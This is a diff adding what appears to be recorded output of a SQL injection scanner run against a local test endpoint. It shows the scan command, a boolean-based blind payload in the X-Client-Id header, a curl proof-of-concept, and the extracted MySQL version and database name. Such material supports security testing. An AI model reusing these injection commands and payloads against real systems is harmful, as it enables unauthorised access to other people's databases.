@@ -1,0 +1,18 @@
+$ sqlex -u http://127.0.0.1:8000/mysql/track -H 'X-Client-Id: 1*' -t B -b --flush-session --threads 8 --banner --current-db
+
+[INFO] testing 'HEADER' parameter 'X-Client-Id'
+[SUCCESS] 'X-Client-Id' is vulnerable
+  Backend  : MySQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  :  AND 07682=7682
+  Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i -H 'X-Client-Id: 1 AND 07682=7682' 'http://127.0.0.1:8000/mysql/track'
+
+[INFO] banner: '8.4.11'
+[INFO] current database: 'shop'
+
+[STATS] 110 requests in 1.0s
+
+[exit=0] [wall=1.0s]
